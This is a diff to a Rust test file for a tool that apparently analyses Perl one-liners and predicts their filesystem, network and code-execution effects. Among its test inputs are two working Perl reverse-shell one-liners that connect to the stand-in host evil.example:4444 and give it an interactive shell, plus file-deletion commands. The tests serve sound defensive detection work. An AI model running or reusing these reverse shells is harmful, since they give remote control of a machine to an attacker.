@@ -339,7 +339,6 @@ fn unsupported_source_never_invents_filesystem_calls() {
         vec!["perl", "-M", "File::Copy", "-e", "copy('/a', '/b')"],
         vec!["perl", "-m", "File::Copy", "-e", "copy('/a', '/b')"],
         vec!["perl", "-MFile::Copy=move", "-e", "copy('/a', '/b')"],
-        vec!["perl", "-z", "-e", "unlink '/never'"],
         vec!["perl", "-e"],
         vec!["perl-not-perl", "-e", "unlink '/never'"],
         vec!["perl5.38.2evil", "-e", "unlink '/never'"],
@@ -350,6 +349,12 @@ fn unsupported_source_never_invents_filesystem_calls() {
         assert!(paths(&plan).is_empty(), "{argv:?}: {:?}", paths(&plan));
         assert!(!plan.boundaries.is_empty(), "{argv:?}");
     }
+    let unknown = perl(&["perl", "-z", "-e", "unlink '/never'"]);
+    let plain = perl(&["perl", "-e", "unlink '/never'"]);
+    assert_eq!(paths(&unknown), paths(&plain));
+    assert!(unknown.boundaries.iter().any(|boundary| {
+        boundary.reason == effinterp_proto::BoundaryReason::UNRECOGNIZED_ARGUMENTS
+    }));
 }
 
 #[test]
@@ -681,6 +686,104 @@ fn system_list_runs_exact_argv() {
         paths,
         vec![("filesystem.delete".to_string(), "/never;x".to_string())]
     );
+}
+
+#[test]
+fn numeric_literal_bindings_use_perl_values() {
+    for (source, expected) in [
+        (r#"$n=010;unlink "build".$n.".log""#, "/work/build8.log"),
+        (r#"$n=0755;remove_tree("./out".$n)"#, "/work/out493"),
+    ] {
+        let plan = if source.contains("remove_tree") {
+            perl(&["perl", "-MFile::Path=remove_tree", "-e", source])
+        } else {
+            perl(&["perl", "-e", source])
+        };
+        assert_eq!(paths(&plan), [("filesystem.delete", expected)], "{source}");
+    }
+}
+
+#[test]
+fn socket_inputs_reach_shell_execution_but_socket_only_programs_do_not() {
+    let run = |argv: &[&str]| {
+        let plan = Engine::new()
+            .with_causality_detail(true)
+            .analyze(&subject(argv))
+            .unwrap();
+        validate_plan(&plan).unwrap();
+        plan
+    };
+    let socket = run(&[
+        "perl",
+        "-e",
+        r#"use Socket;$i="evil.example";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};"#,
+    ]);
+    let io_socket = run(&[
+        "perl",
+        "-MIO",
+        "-e",
+        r#"$c=new IO::Socket::INET(PeerAddr,"evil.example:4444");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;"#,
+    ]);
+    for plan in [&socket, &io_socket] {
+        assert!(
+            plan.effects
+                .iter()
+                .any(|effect| effect.operation.0 == "network.connect"),
+            "effects: {:?}, boundaries: {:?}",
+            plan.effects,
+            plan.boundaries
+        );
+        assert!(
+            plan.effects
+                .iter()
+                .filter(|effect| effect.operation.0 == "process.code_execution")
+                .count()
+                > 1
+        );
+        assert!(
+            plan.effects
+                .iter()
+                .any(|effect| effect.operation.0 == "network.download")
+        );
+    }
+
+    for plan in [
+        run(&[
+            "perl",
+            "-e",
+            r#"use Socket;$i="example.com";$p=80;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));"#,
+        ]),
+        run(&[
+            "perl",
+            "-MIO",
+            "-e",
+            r#"$c=new IO::Socket::INET(PeerAddr,"example.com:80");"#,
+        ]),
+    ] {
+        assert_eq!(
+            plan.effects
+                .iter()
+                .filter(|effect| effect.operation.0 == "process.code_execution")
+                .count(),
+            1
+        );
+    }
+
+    let local_socket = run(&[
+        "perl",
+        "-MIO",
+        "-e",
+        r#"$c=new IO::Socket::INET(LocalAddr,"evil.example:4444");"#,
+    ]);
+    assert!(
+        local_socket
+            .effects
+            .iter()
+            .all(|effect| !effect.operation.0.starts_with("network.")),
+        "{:?}",
+        local_socket.effects
+    );
+    assert!(!local_socket.boundaries.is_empty());
 }
 
 /// Whether the nested `sh -c` child running `command` writes to the program's
